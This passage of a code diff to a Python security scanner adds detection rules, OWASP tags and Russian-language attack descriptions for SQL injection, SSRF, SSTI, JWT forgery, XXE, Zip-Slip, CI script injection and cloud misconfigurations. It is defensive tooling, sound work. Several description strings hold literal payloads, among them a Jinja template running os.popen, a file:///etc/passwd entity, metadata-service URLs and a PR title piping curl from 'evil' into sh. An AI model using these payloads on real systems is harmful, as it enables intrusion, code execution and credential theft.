@@ -108,12 +108,15 @@ class RichFinding:
     recommendation: str
     code_snippet: str = ""
     suggested_fix: str | None = None
+    owasp: str = ""
+    attack_scenario: str = ""
     fingerprint: str = ""
 
     def finalize(self) -> "RichFinding":
         self.title = mask_secrets(self.title)
         self.description = mask_secrets(self.description)
         self.code_snippet = mask_secrets(self.code_snippet)
+        self.attack_scenario = mask_secrets(self.attack_scenario)
         self.file_path = normalize_file_path(self.file_path)
         self.fingerprint = compute_fingerprint(
             tool=self.tool,
@@ -130,9 +133,11 @@ class RichFinding:
             "tool": self.tool,
             "rule_id": self.rule_id,
             "cwe": self.cwe,
+            "owasp": self.owasp,
             "category": self.category,
             "title": self.title,
             "description": self.description,
+            "attack_scenario": self.attack_scenario,
             "severity": self.severity.value,
             "raw_severity": self.raw_severity,
             "file_path": self.file_path,
@@ -208,22 +213,25 @@ class _PythonAstSecurityVisitor(ast.NodeVisitor):
 
     def visit_Assign(self, node: ast.Assign) -> None:
         self.node_count += 1
+        ln = getattr(node, "lineno", 1)
+        end_ln = getattr(node, "end_lineno", ln) or ln
+
         # Check SQL query assigned to a variable via f-string / concatenation
         if isinstance(node.value, ast.JoinedStr):
             joined_const = "".join(
                 v.value for v in node.value.values if isinstance(v, ast.Constant) and isinstance(v.value, str)
             )
             if re.search(r"\b(SELECT|INSERT\s+INTO|UPDATE\s+\w+\s+SET|DELETE\s+FROM)\b", joined_const, re.IGNORECASE):
-                ln = getattr(node, "lineno", 1)
-                end_ln = getattr(node, "end_lineno", ln) or ln
                 self.findings.append(
                     RichFinding(
                         tool="semgrep",
                         rule_id="vanguard.python.ast.formatted-sql-query",
                         cwe="CWE-89",
+                        owasp="OWASP A03:2021 Injection",
                         category="SAST / Injection",
                         title="SQL Injection via f-string query construction",
                         description="AST detected an f-string interpolating runtime variables directly into an SQL statement.",
+                        attack_scenario="Атакующий передаёт `' OR 1=1 --` вместо параметра и получает доступ ко всем строкам базы данных или удаляет таблицы.",
                         severity=Severity.CRITICAL,
                         raw_severity="ERROR",
                         file_path=self.rel_path,
@@ -232,6 +240,78 @@ class _PythonAstSecurityVisitor(ast.NodeVisitor):
                         recommendation="Replace f-string SQL with parameterized bound placeholders: cursor.execute('SELECT ... WHERE col = ?', (val,))",
                         code_snippet=_safe_line_snippet(self.lines, ln),
                         suggested_fix='cursor.execute("SELECT id, email FROM users WHERE username = ?", (username,))',
+                    ).finalize()
+                )
+
+        # Check predictable PRNG (`random.*`) used for security tokens / OTP / secrets (CWE-338)
+        target_names = [t.id.lower() for t in node.targets if isinstance(t, ast.Name)]
+        if any(
+            any(tok in tn for tok in ("token", "secret", "otp", "nonce", "key", "salt", "passwd", "password", "csrf"))
+            for tn in target_names
+        ):
+            rhs_src = ""
+            try:
+                rhs_src = ast.unparse(node.value)
+            except Exception:
+                pass
+            if re.search(r"\brandom\.(choice|choices|randint|randrange|random|getrandbits)\s*\(", rhs_src):
+                self.findings.append(
+                    RichFinding(
+                        tool="semgrep",
+                        rule_id="vanguard.python.ast.insecure-random-token",
+                        cwe="CWE-338",
+                        owasp="OWASP A02:2021 Cryptographic Failures",
+                        category="SAST / Cryptography",
+                        title="Predictable PRNG (random.*) used for security secret or token",
+                        description="Python's `random` module uses Mersenne Twister, which is NOT cryptographically secure and can be predicted from observed outputs.",
+                        attack_scenario="Собрав 624 значения PRNG или подобрав seed по времени запуска, злоумышленник предсказывает будущие OTP-коды, токены сброса пароля или сессионные ключи.",
+                        severity=Severity.HIGH,
+                        raw_severity="ERROR",
+                        file_path=self.rel_path,
+                        line_start=ln,
+                        line_end=end_ln,
+                        recommendation="Use Python's CSPRNG `secrets.token_urlsafe(32)` or `secrets.choice()` for all security tokens.",
+                        code_snippet=_safe_line_snippet(self.lines, ln),
+                        suggested_fix="token = secrets.token_urlsafe(32)",
+                    ).finalize()
+                )
+
+        self.generic_visit(node)
+
+    def visit_Compare(self, node: ast.Compare) -> None:
+        self.node_count += 1
+        # Detect timing side-channel (`==` / `!=`) on HMAC signatures / digests / API keys (CWE-208)
+        if any(isinstance(op, (ast.Eq, ast.NotEq)) for op in node.ops):
+            operands = [node.left, *node.comparators]
+            sensitive_hits = []
+            for op in operands:
+                if isinstance(op, ast.Name):
+                    sensitive_hits.append(op.id.lower())
+                elif isinstance(op, ast.Attribute):
+                    sensitive_hits.append(op.attr.lower())
+            if any(
+                any(k in nm for k in ("signature", "hmac", "digest", "api_key", "webhook_secret", "auth_token"))
+                for nm in sensitive_hits
+            ):
+                ln = getattr(node, "lineno", 1)
+                self.findings.append(
+                    RichFinding(
+                        tool="semgrep",
+                        rule_id="vanguard.python.ast.timing-side-channel",
+                        cwe="CWE-208",
+                        owasp="OWASP A02:2021 Cryptographic Failures",
+                        category="SAST / Side-Channel",
+                        title="Non-constant-time comparison of cryptographic signature or secret",
+                        description="Comparing signatures, HMAC digests, or API tokens with `==` short-circuits on the first mismatched byte, leaking timing information.",
+                        attack_scenario="Атакующий замеряет микросекундные задержки ответа сервера при побайтовом переборе и подделывает подпись webhook или API-ключ.",
+                        severity=Severity.MEDIUM,
+                        raw_severity="WARNING",
+                        file_path=self.rel_path,
+                        line_start=ln,
+                        line_end=ln,
+                        recommendation="Use constant-time comparison `hmac.compare_digest(expected, provided)`.",
+                        code_snippet=_safe_line_snippet(self.lines, ln),
+                        suggested_fix="hmac.compare_digest(expected_signature, provided_signature)",
                     ).finalize()
                 )
         self.generic_visit(node)
@@ -399,9 +479,11 @@ class _PythonAstSecurityVisitor(ast.NodeVisitor):
                         tool="semgrep",
                         rule_id="vanguard.python.ast.tls-verify-disabled",
                         cwe="CWE-295",
+                        owasp="OWASP A07:2021 Identification & Auth",
                         category="SAST / Transport Security",
                         title="TLS X.509 certificate verification disabled (verify=False)",
                         description="Disabling certificate validation exposes HTTPS requests to active man-in-the-middle interception.",
+                        attack_scenario="Злоумышленник в сети (MITM) подставляет самоподписанный сертификат и перехватывает токены и данные в открытом виде.",
                         severity=Severity.MEDIUM,
                         raw_severity="WARNING",
                         file_path=self.rel_path,
@@ -411,6 +493,222 @@ class _PythonAstSecurityVisitor(ast.NodeVisitor):
                         code_snippet=_safe_line_snippet(self.lines, ln),
                     ).finalize()
                 )
+
+        # 6. SSRF — Server-Side Request Forgery (CWE-918)
+        if name in (
+            "requests.get",
+            "requests.post",
+            "requests.put",
+            "requests.delete",
+            "requests.request",
+            "httpx.get",
+            "httpx.post",
+            "httpx.request",
+            "urllib.request.urlopen",
+            "urlopen",
+        ):
+            url_arg = node.args[0] if node.args else next((kw.value for kw in node.keywords if kw.arg == "url"), None)
+            if url_arg is not None and not isinstance(url_arg, ast.Constant):
+                self.findings.append(
+                    RichFinding(
+                        tool="semgrep",
+                        rule_id="vanguard.python.ast.ssrf-dynamic-url",
+                        cwe="CWE-918",
+                        owasp="OWASP A10:2021 SSRF",
+                        category="SAST / SSRF",
+                        title=f"Potential Server-Side Request Forgery (SSRF) in {name}()",
+                        description="Outbound HTTP client receives a non-constant URL expression without visible allowlist validation.",
+                        attack_scenario="Атакующий подставляет внутренний адрес (`http://169.254.169.254/latest/meta-data/` или `http://127.0.0.1:6379`) и выгружает облачные IAM-ключи или атакует внутренние сервисы.",
+                        severity=Severity.HIGH,
+                        raw_severity="ERROR",
+                        file_path=self.rel_path,
+                        line_start=ln,
+                        line_end=end_ln,
+                        recommendation="Validate URL scheme (`https`), resolve DNS and block private/link-local IP ranges, or enforce an explicit domain allowlist.",
+                        code_snippet=_safe_line_snippet(self.lines, ln),
+                        suggested_fix="validate_allowed_https_url(target_url); requests.get(target_url, timeout=5, allow_redirects=False)",
+                    ).finalize()
+                )
+
+        # 7. SSTI — Server-Side Template Injection (CWE-1336)
+        if name in ("jinja2.Template", "Template", "render_template_string", "flask.render_template_string"):
+            if node.args and not isinstance(node.args[0], ast.Constant):
+                self.findings.append(
+                    RichFinding(
+                        tool="semgrep",
+                        rule_id="vanguard.python.ast.ssti-template-injection",
+                        cwe="CWE-1336",
+                        owasp="OWASP A03:2021 Injection",
+                        category="SAST / SSTI",
+                        title=f"Server-Side Template Injection (SSTI) via {name}()",
+                        description="Dynamic input is compiled directly as a Jinja2 template string rather than passed as a template context variable.",
+                        attack_scenario="Атакующий передаёт `{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}` и получает полное удалённое выполнение кода (RCE) на сервере.",
+                        severity=Severity.CRITICAL,
+                        raw_severity="ERROR",
+                        file_path=self.rel_path,
+                        line_start=ln,
+                        line_end=end_ln,
+                        recommendation="Render static template files via `render_template('page.html', data=user_input)` instead of compiling user strings.",
+                        code_snippet=_safe_line_snippet(self.lines, ln),
+                        suggested_fix="render_template('view.html', content=user_input)",
+                    ).finalize()
+                )
+
+        # 8. JWT Signature Verification Bypass / alg=none (CWE-347)
+        if name in ("jwt.decode", "jose.jwt.decode"):
+            call_src = ""
+            try:
+                call_src = ast.unparse(node)
+            except Exception:
+                pass
+            if (
+                re.search(r"verify_signature['\"]?\s*:\s*False", call_src)
+                or re.search(r"verify\s*=\s*False", call_src)
+                or re.search(r"algorithms\s*=\s*\[[^\]]*['\"]none['\"]", call_src, re.IGNORECASE)
+            ):
+                self.findings.append(
+                    RichFinding(
+                        tool="semgrep",
+                        rule_id="vanguard.python.ast.jwt-signature-bypass",
+                        cwe="CWE-347",
+                        owasp="OWASP A07:2021 Identification & Auth",
+                        category="SAST / Auth Bypass",
+                        title="JWT cryptographic signature verification disabled or 'none' algorithm allowed",
+                        description="Decoding JWT tokens without verifying their cryptographic signature allows forging arbitrary user identities and admin claims.",
+                        attack_scenario="Злоумышленник меняет payload токена на `{\"role\": \"admin\"}` с заголовком `alg: none` и получает права администратора без знания секретного ключа.",
+                        severity=Severity.CRITICAL,
+                        raw_severity="ERROR",
+                        file_path=self.rel_path,
+                        line_start=ln,
+                        line_end=end_ln,
+                        recommendation="Always enforce explicit strong algorithms (e.g. `algorithms=['HS256']` or `['RS256']`) with signature verification enabled.",
+                        code_snippet=_safe_line_snippet(self.lines, ln),
+                        suggested_fix='jwt.decode(token, SECRET_KEY, algorithms=["HS256"])',
+                    ).finalize()
+                )
+
+        # 9. XXE — XML External Entity Injection (CWE-611)
+        if name in (
+            "ET.fromstring",
+            "ET.parse",
+            "ElementTree.fromstring",
+            "ElementTree.parse",
+            "xml.etree.ElementTree.fromstring",
+            "minidom.parseString",
+            "pulldom.parseString",
+            "lxml.etree.XMLParser",
+            "etree.XMLParser",
+        ):
+            call_src = ""
+            try:
+                call_src = ast.unparse(node)
+            except Exception:
+                pass
+            is_lxml_safe = "XMLParser" in name and "resolve_entities=False" in call_src
+            if not is_lxml_safe:
+                self.findings.append(
+                    RichFinding(
+                        tool="semgrep",
+                        rule_id="vanguard.python.ast.xxe-xml-parser",
+                        cwe="CWE-611",
+                        owasp="OWASP A05:2021 Security Misconfiguration",
+                        category="SAST / XXE",
+                        title=f"Unsafe XML parser ({name}) susceptible to XXE / Billion Laughs DoS",
+                        description="Standard XML parsers can expand external entities or exponential entity graphs (Billion Laughs), leaking local files or exhausting RAM.",
+                        attack_scenario="Атакующий загружает XML с `<!ENTITY xxe SYSTEM \"file:///etc/passwd\">` и читает локальные файлы сервера или вызывает DoS переполнением памяти.",
+                        severity=Severity.HIGH,
+                        raw_severity="ERROR",
+                        file_path=self.rel_path,
+                        line_start=ln,
+                        line_end=end_ln,
+                        recommendation="Use `defusedxml.ElementTree` or configure `lxml.etree.XMLParser(resolve_entities=False, no_network=True)`.",
+                        code_snippet=_safe_line_snippet(self.lines, ln),
+                        suggested_fix="from defusedxml import ElementTree as ET; ET.fromstring(xml_data)",
+                    ).finalize()
+                )
+
+        # 10. Zip-Slip / Tar-Slip Archive Path Traversal (CWE-22)
+        if name.endswith(".extractall") or name.endswith(".extract"):
+            has_filter = any(kw.arg == "filter" for kw in node.keywords)
+            if not has_filter:
+                self.findings.append(
+                    RichFinding(
+                        tool="semgrep",
+                        rule_id="vanguard.python.ast.archive-zip-slip",
+                        cwe="CWE-22",
+                        owasp="OWASP A01:2021 Broken Access Control",
+                        category="SAST / Path Traversal",
+                        title=f"Unsafe archive extraction ({name}) vulnerable to Zip-Slip / Tar-Slip",
+                        description="Extracting untrusted `.tar`/`.zip` archives without validating member paths allows overwriting arbitrary files outside the target directory.",
+                        attack_scenario="Вредоносный архив содержит файл `../../../../root/.ssh/authorized_keys` или перезаписывает `app.py`, приводя к RCE.",
+                        severity=Severity.HIGH,
+                        raw_severity="ERROR",
+                        file_path=self.rel_path,
+                        line_start=ln,
+                        line_end=end_ln,
+                        recommendation="Pass `filter='data'` for Python 3.12+ `tarfile.extractall()` or assert every resolved member path stays inside the destination directory.",
+                        code_snippet=_safe_line_snippet(self.lines, ln),
+                        suggested_fix="tar.extractall(path=dest_dir, filter='data')",
+                    ).finalize()
+                )
+
+        # 11. CORS Wildcard + Credentials Hijacking (CWE-942)
+        if name in ("add_middleware", "app.add_middleware", "CORSMiddleware"):
+            call_src = ""
+            try:
+                call_src = ast.unparse(node)
+            except Exception:
+                pass
+            if (
+                "CORSMiddleware" in call_src
+                and re.search(r"allow_origins\s*=\s*\[\s*['\"]\*['\"]\s*\]", call_src)
+                and "allow_credentials=True" in call_src
+            ):
+                self.findings.append(
+                    RichFinding(
+                        tool="semgrep",
+                        rule_id="vanguard.python.ast.cors-wildcard-credentials",
+                        cwe="CWE-942",
+                        owasp="OWASP A05:2021 Security Misconfiguration",
+                        category="SAST / API Security",
+                        title="Overly permissive CORS policy: allow_origins=['*'] with allow_credentials=True",
+                        description="Combining wildcard CORS origins with credentials lets any malicious website issue authenticated cross-origin API requests.",
+                        attack_scenario="Пользователь заходит на сайт злоумышленника, и JS-скрипт от его имени читает приватные данные из вашего API с его куками/авторизацией.",
+                        severity=Severity.HIGH,
+                        raw_severity="ERROR",
+                        file_path=self.rel_path,
+                        line_start=ln,
+                        line_end=end_ln,
+                        recommendation="Restrict `allow_origins` to an explicit list of trusted frontend domains.",
+                        code_snippet=_safe_line_snippet(self.lines, ln),
+                        suggested_fix='allow_origins=["https://app.example.com"], allow_credentials=True',
+                    ).finalize()
+                )
+
+        # 12. Exposed Flask / Werkzeug Debug Mode (CWE-489)
+        if name.endswith(".run"):
+            for kw in node.keywords:
+                if kw.arg == "debug" and isinstance(kw.value, ast.Constant) and kw.value.value is True:
+                    self.findings.append(
+                        RichFinding(
+                            tool="semgrep",
+                            rule_id="vanguard.python.ast.debug-mode-enabled",
+                            cwe="CWE-489",
+                            owasp="OWASP A05:2021 Security Misconfiguration",
+                            category="SAST / Misconfiguration",
+                            title="Interactive web debugger enabled in code (debug=True)",
+                            description="Running Flask/Werkzeug with `debug=True` exposes full stack traces, environment secrets, and interactive Python console RCE.",
+                            attack_scenario="При вызове исключения атакующий видит исходный код и переменные окружения, а при доступности консоли Werkzeug — выполняет произвольный Python-код.",
+                            severity=Severity.HIGH,
+                            raw_severity="ERROR",
+                            file_path=self.rel_path,
+                            line_start=ln,
+                            line_end=end_ln,
+                            recommendation="Disable debug mode in code and control it strictly via environment variables (`debug=False`).",
+                            code_snippet=_safe_line_snippet(self.lines, ln),
+                            suggested_fix="app.run(host='127.0.0.1', port=8000, debug=False)",
+                        ).finalize()
+                    )
 
         self.generic_visit(node)
 
@@ -471,6 +769,116 @@ MULTI_LANG_SAST_RULES: list[tuple[set[str], str, str, Severity, str, str, str, r
         re.compile(r"\b(gets|strcpy|strcat|sprintf)\s*\("),
         "snprintf(buf, sizeof(buf), \"%s\", input);",
     ),
+    (
+        {".js", ".jsx", ".ts", ".tsx"},
+        "vanguard.js.prototype-pollution",
+        "CWE-1321",
+        Severity.HIGH,
+        "Potential Prototype Pollution via unsafe object merge",
+        "Merging untrusted request bodies into objects allows injecting `__proto__` / `constructor.prototype` keys to alter global app logic.",
+        "Validate input keys with Zod/Joi or strip `__proto__`, `constructor`, and `prototype` keys before merging.",
+        re.compile(r"(?:Object\.assign|_\.merge|lodash\.merge|deepmerge)\s*\([^)]*req\.(?:body|query|params)|__proto__"),
+        "const safeInput = schema.parse(req.body);",
+    ),
+    (
+        {".js", ".jsx", ".ts", ".tsx"},
+        "vanguard.js.nosql-injection",
+        "CWE-943",
+        Severity.CRITICAL,
+        "NoSQL Injection via unsanitized request object in query",
+        "Passing `req.body` or `$where` directly into MongoDB/Mongoose queries lets attackers inject operators like `{\"$ne\": null}` to bypass login.",
+        "Explicitly cast query fields to primitive types (`String(req.body.email)`) and forbid `$where`.",
+        re.compile(r"\.(?:find|findOne|findOneAndUpdate|deleteMany)\s*\(\s*req\.(?:body|query)\b|\$where\s*:"),
+        "await User.findOne({ email: String(req.body.email) });",
+    ),
+    (
+        {".js", ".jsx", ".ts", ".tsx"},
+        "vanguard.js.jwt-unverified-decode",
+        "CWE-347",
+        Severity.CRITICAL,
+        "JWT decoded without cryptographic signature verification or 'none' alg",
+        "`jwt.decode()` only Base64-decodes the payload without verifying the signature, allowing forged admin tokens.",
+        "Always use `jwt.verify(token, secret, { algorithms: ['HS256'] })` for authentication decisions.",
+        re.compile(r"\bjwt\.decode\s*\(|algorithms\s*:\s*\[\s*['\"]none['\"]", re.IGNORECASE),
+        "const claims = jwt.verify(token, process.env.JWT_SECRET, { algorithms: ['HS256'] });",
+    ),
+    (
+        {".js", ".jsx", ".ts", ".tsx"},
+        "vanguard.js.ssrf-user-url",
+        "CWE-918",
+        Severity.HIGH,
+        "Potential SSRF: outbound fetch/axios with user-controlled URL",
+        "Sending server-side HTTP requests directly to `req.query`/`req.body` URLs exposes internal services and cloud metadata endpoints.",
+        "Enforce an explicit hostname allowlist and block private/loopback IP ranges.",
+        re.compile(r"\b(?:fetch|axios\.(?:get|post|request))\s*\([^)]*req\.(?:query|body|params)\b"),
+        "assertAllowedHost(targetUrl); await fetch(targetUrl);",
+    ),
+    (
+        {".js", ".jsx", ".ts", ".tsx"},
+        "vanguard.node.tls-reject-disabled",
+        "CWE-295",
+        Severity.HIGH,
+        "Node.js TLS certificate verification globally disabled",
+        "Setting `NODE_TLS_REJECT_UNAUTHORIZED = '0'` or `rejectUnauthorized: false` disables HTTPS certificate checks process-wide.",
+        "Remove `NODE_TLS_REJECT_UNAUTHORIZED='0'` and configure trusted CA certificates.",
+        re.compile(r"NODE_TLS_REJECT_UNAUTHORIZED\s*=\s*['\"]?0['\"]?|rejectUnauthorized\s*:\s*false"),
+        "rejectUnauthorized: true",
+    ),
+    (
+        {".go"},
+        "vanguard.go.sql-injection",
+        "CWE-89",
+        Severity.CRITICAL,
+        "Go SQL Injection via fmt.Sprintf in database query",
+        "Interpolating variables via `fmt.Sprintf` inside `db.Query`/`db.Exec` allows SQL injection.",
+        "Use parameterized query placeholders (`$1`, `?`) passed as variadic arguments.",
+        re.compile(r"\.(?:Query|QueryRow|Exec)\s*\(\s*fmt\.Sprintf\s*\("),
+        'db.Query("SELECT id FROM users WHERE name = $1", name)',
+    ),
+    (
+        {".go"},
+        "vanguard.go.shell-exec",
+        "CWE-78",
+        Severity.HIGH,
+        "Go OS Command Injection via shell invocation (sh -c)",
+        "Passing interpolated strings to `exec.Command(\"sh\", \"-c\", ...)` allows command injection.",
+        "Invoke the target binary directly with separate argument parameters (`exec.Command(bin, arg1)`).",
+        re.compile(r'exec\.Command\s*\(\s*"(?:sh|bash|cmd|powershell)"\s*,\s*"(?:-c|/C)"'),
+        'exec.Command("git", "status", "--short")',
+    ),
+    (
+        {".php"},
+        "vanguard.php.unsafe-unserialize",
+        "CWE-502",
+        Severity.CRITICAL,
+        "PHP Object Injection via unserialize() on user input",
+        "Deserializing untrusted `$_GET/$_POST/$_COOKIE` triggers PHP magic method gadget chains (RCE).",
+        "Use `json_decode()` or pass `['allowed_classes' => false]`.",
+        re.compile(r"\bunserialize\s*\(\s*\$_(?:GET|POST|COOKIE|REQUEST)"),
+        "json_decode($_POST['payload'], true);",
+    ),
+    (
+        {".php"},
+        "vanguard.php.file-inclusion-or-rce",
+        "CWE-98",
+        Severity.CRITICAL,
+        "PHP File Inclusion (LFI/RFI) or direct shell execution",
+        "Including user-controlled paths or calling `shell_exec`/`system`/`passthru` leads directly to Remote Code Execution.",
+        "Map user input against a strict static allowlist of permitted files or actions.",
+        re.compile(r"\b(?:include|require)(?:_once)?\s*\(?[^;\n]*\$_(?:GET|POST|REQUEST)|\b(?:shell_exec|passthru|system)\s*\("),
+        None,
+    ),
+    (
+        {".java"},
+        "vanguard.java.unsafe-deserialization-or-jndi",
+        "CWE-502",
+        Severity.CRITICAL,
+        "Java Unsafe Deserialization (readObject) or JNDI Lookup Injection",
+        "Calling `ObjectInputStream.readObject()` or `InitialContext.lookup()` on untrusted data enables remote class loading and RCE.",
+        "Replace Java serialization with JSON/Protobuf and forbid dynamic JNDI lookups on external inputs.",
+        re.compile(r"\bObjectInputStream\b.*\breadObject\s*\(|\bInitialContext\s*\(\s*\)\.lookup\s*\("),
+        None,
+    ),
 ]
 
 SECRET_DETECTION_RULES: list[tuple[str, Severity, str, re.Pattern[str]]] = [
@@ -478,8 +886,12 @@ SECRET_DETECTION_RULES: list[tuple[str, Severity, str, re.Pattern[str]]] = [
     ("github-pat", Severity.CRITICAL, "Hardcoded GitHub Personal Access Token", re.compile(r"\bgh[pousr]_[A-Za-z0-9]{20,}\b")),
     ("gitlab-pat", Severity.CRITICAL, "Hardcoded GitLab Access Token", re.compile(r"\bglpat-[A-Za-z0-9\-_]{20,}\b")),
     ("openai-or-stripe-key", Severity.CRITICAL, "Hardcoded API Secret Key (sk-...)", re.compile(r"\bsk-(?:live|test|proj)?[A-Za-z0-9\-_]{20,}\b")),
+    ("google-api-key", Severity.HIGH, "Hardcoded Google Cloud / Firebase API Key", re.compile(r"\bAIza[0-9A-Za-z\-_]{35}\b")),
+    ("telegram-bot-token", Severity.CRITICAL, "Hardcoded Telegram Bot Token", re.compile(r"\b\d{8,10}:AA[A-Za-z0-9_-]{33}\b")),
+    ("discord-webhook", Severity.HIGH, "Hardcoded Discord Webhook Secret URL", re.compile(r"https://discord(?:app)?\.com/api/webhooks/\d+/[A-Za-z0-9_-]{20,}")),
     ("slack-token", Severity.HIGH, "Hardcoded Slack Webhook / Bot Token", re.compile(r"\bxox[baprs]-[0-9A-Za-z\-]{10,}\b")),
     ("private-key-pem", Severity.CRITICAL, "Embedded PEM Cryptographic Private Key", re.compile(r"-----BEGIN [A-Z ]*PRIVATE KEY-----")),
+    ("hardcoded-jwt", Severity.HIGH, "Hardcoded Signed JWT Bearer Token", re.compile(r"\beyJ[A-Za-z0-9_-]{12,}\.eyJ[A-Za-z0-9_-]{12,}\.[A-Za-z0-9_-]{16,}\b")),
     (
         "database-uri-password",
         Severity.HIGH,
@@ -660,9 +1072,11 @@ def _scan_iac_file(rel_path: str, filename: str, lines: list[str]) -> list[RichF
                         tool="trivy",
                         rule_id="DS029",
                         cwe="CWE-250",
+                        owasp="Cloud / Container Escape",
                         category="IaC / Container",
                         title="Host Docker daemon socket mounted inside container",
                         description="Mounting `/var/run/docker.sock` gives the container unrestricted root control over the host daemon.",
+                        attack_scenario="Злоумышленник внутри контейнера запускает новый привилегированный контейнер с монтированием `/` хоста и получает root на сервере.",
                         severity=Severity.CRITICAL,
                         raw_severity="CRITICAL",
                         file_path=rel_path,
@@ -672,6 +1086,185 @@ def _scan_iac_file(rel_path: str, filename: str, lines: list[str]) -> list[RichF
                         code_snippet=_safe_line_snippet(lines, idx),
                     ).finalize()
                 )
+            if re.search(r"\b(hostNetwork|hostPID|hostIPC)\s*:\s*true", line):
+                findings.append(
+                    RichFinding(
+                        tool="trivy",
+                        rule_id="KSV009",
+                        cwe="CWE-250",
+                        owasp="Kubernetes Security",
+                        category="IaC / Kubernetes",
+                        title="Kubernetes pod shares host namespace (hostNetwork / hostPID / hostIPC)",
+                        description="Sharing host namespaces allows inspecting host processes, sniffing node traffic, and escalating to node root.",
+                        attack_scenario="Скомпрометированный под читает секреты соседних контейнеров через `/proc` или перехватывает трафик других сервисов на узле.",
+                        severity=Severity.HIGH,
+                        raw_severity="HIGH",
+                        file_path=rel_path,
+                        line_start=idx,
+                        line_end=idx,
+                        recommendation="Set `hostNetwork: false`, `hostPID: false`, `hostIPC: false`.",
+                        code_snippet=_safe_line_snippet(lines, idx),
+                        suggested_fix="hostPID: false",
+                    ).finalize()
+                )
+            if re.search(r"allowPrivilegeEscalation\s*:\s*true", line):
+                findings.append(
+                    RichFinding(
+                        tool="trivy",
+                        rule_id="KSV003",
+                        cwe="CWE-250",
+                        owasp="Kubernetes Security",
+                        category="IaC / Kubernetes",
+                        title="Kubernetes container permits privilege escalation",
+                        description="`allowPrivilegeEscalation: true` allows setuid binaries or kernel exploits to gain more privileges than parent process.",
+                        attack_scenario="Атакующий использует SUID-бинарник внутри образа для повышения прав до root.",
+                        severity=Severity.HIGH,
+                        raw_severity="HIGH",
+                        file_path=rel_path,
+                        line_start=idx,
+                        line_end=idx,
+                        recommendation="Set `securityContext.allowPrivilegeEscalation: false`.",
+                        code_snippet=_safe_line_snippet(lines, idx),
+                        suggested_fix="allowPrivilegeEscalation: false",
+                    ).finalize()
+                )
+            if re.search(r"\b(SYS_ADMIN|NET_ADMIN|SYS_PTRACE)\b", line):
+                findings.append(
+                    RichFinding(
+                        tool="trivy",
+                        rule_id="KSV022",
+                        cwe="CWE-250",
+                        owasp="Kubernetes Security",
+                        category="IaC / Kubernetes",
+                        title="Dangerous Linux capability granted (SYS_ADMIN / NET_ADMIN / SYS_PTRACE)",
+                        description="Granting broad kernel capabilities allows container breakout and host debugging.",
+                        attack_scenario="С правом `SYS_ADMIN` или `SYS_PTRACE` атакующий выходит за пределы контейнера на хост.",
+                        severity=Severity.CRITICAL,
+                        raw_severity="CRITICAL",
+                        file_path=rel_path,
+                        line_start=idx,
+                        line_end=idx,
+                        recommendation="Drop ALL capabilities (`drop: [ALL]`) and add only minimal required capabilities.",
+                        code_snippet=_safe_line_snippet(lines, idx),
+                    ).finalize()
+                )
+            # GitHub Actions CI/CD Supply-Chain Script Injection (Pwn Request — CWE-94)
+            if ".github/workflows" in rel_path.replace("\\", "/") or "workflows/" in rel_path.replace("\\", "/"):
+                if re.search(
+                    r"\$\{\{\s*github\.event\.(?:issue\.title|issue\.body|pull_request\.title|pull_request\.body|comment\.body|review\.body|head_commit\.message)|github\.head_ref\s*\}\}",
+                    line,
+                ):
+                    findings.append(
+                        RichFinding(
+                            tool="semgrep",
+                            rule_id="vanguard.cicd.gha-script-injection",
+                            cwe="CWE-94",
+                            owasp="OWASP CI/CD-SEC-4",
+                            category="CI/CD Supply Chain",
+                            title="GitHub Actions Script Injection via untrusted event expression",
+                            description="Interpolating attacker-controlled PR/issue titles or branch names directly inside `${{ ... }}` in shell steps enables CI runner RCE.",
+                            attack_scenario="Злоумышленник открывает Pull Request с названием `test\"; curl https://evil/x | sh #`, выполняет код в CI-раннере и крадёт секреты репозитория.",
+                            severity=Severity.CRITICAL,
+                            raw_severity="CRITICAL",
+                            file_path=rel_path,
+                            line_start=idx,
+                            line_end=idx,
+                            recommendation="Pass the expression through an intermediate `env:` variable and quote `\"$ENV_VAR\"` inside `run:`.",
+                            code_snippet=_safe_line_snippet(lines, idx),
+                        ).finalize()
+                    )
+                if re.search(r"permissions\s*:\s*write-all", line):
+                    findings.append(
+                        RichFinding(
+                            tool="trivy",
+                            rule_id="vanguard.cicd.gha-write-all",
+                            cwe="CWE-250",
+                            owasp="OWASP CI/CD-SEC-2",
+                            category="CI/CD Supply Chain",
+                            title="GitHub Actions workflow requests `permissions: write-all`",
+                            description="Granting unrestricted write permissions to `GITHUB_TOKEN` violates least privilege across all jobs.",
+                            attack_scenario="При компрометации любой зависимости в CI атакующий может пушить вредоносные коммиты и публиковать поддельные релизы.",
+                            severity=Severity.HIGH,
+                            raw_severity="HIGH",
+                            file_path=rel_path,
+                            line_start=idx,
+                            line_end=idx,
+                            recommendation="Restrict `permissions` to minimal scopes (e.g. `contents: read`).",
+                            code_snippet=_safe_line_snippet(lines, idx),
+                            suggested_fix="permissions:\n  contents: read",
+                        ).finalize()
+                    )
+
+    # Terraform / AWS Cloud IaC Misconfiguration Audit (.tf)
+    if lower_name.endswith(".tf"):
+        full_tf = "\n".join(lines)
+        for idx, line in enumerate(lines, start=1):
+            if re.search(r'cidr_blocks\s*=\s*\[\s*"0\.0\.0\.0/0"\s*\]', line):
+                ctx = "\n".join(lines[max(0, idx - 6) : min(len(lines), idx + 4)])
+                if re.search(r"\b(22|3389|5432|3306|27017|6379)\b", ctx):
+                    findings.append(
+                        RichFinding(
+                            tool="trivy",
+                            rule_id="AVD-AWS-0107",
+                            cwe="CWE-284",
+                            owasp="Cloud Infrastructure Security",
+                            category="IaC / Terraform Cloud",
+                            title="Security Group exposes SSH/RDP/Database port to the entire Internet (0.0.0.0/0)",
+                            description="Ingress rule opens administrative or database ports publicly to `0.0.0.0/0`.",
+                            attack_scenario="Сканеры в интернете мгновенно находят открытый порт SSH/PostgreSQL/Redis и проводят брутфорс или эксплуатацию уязвимостей.",
+                            severity=Severity.CRITICAL,
+                            raw_severity="CRITICAL",
+                            file_path=rel_path,
+                            line_start=idx,
+                            line_end=idx,
+                            recommendation="Restrict `cidr_blocks` to your VPN/bastion subnet instead of `0.0.0.0/0`.",
+                            code_snippet=_safe_line_snippet(lines, idx),
+                            suggested_fix='cidr_blocks = ["10.0.0.0/16"]',
+                        ).finalize()
+                    )
+            if re.search(r'acl\s*=\s*"public-read(?:-write)?"', line):
+                findings.append(
+                    RichFinding(
+                        tool="trivy",
+                        rule_id="AVD-AWS-0086",
+                        cwe="CWE-732",
+                        owasp="Cloud Infrastructure Security",
+                        category="IaC / Terraform Cloud",
+                        title="Publicly readable/writable cloud storage bucket ACL",
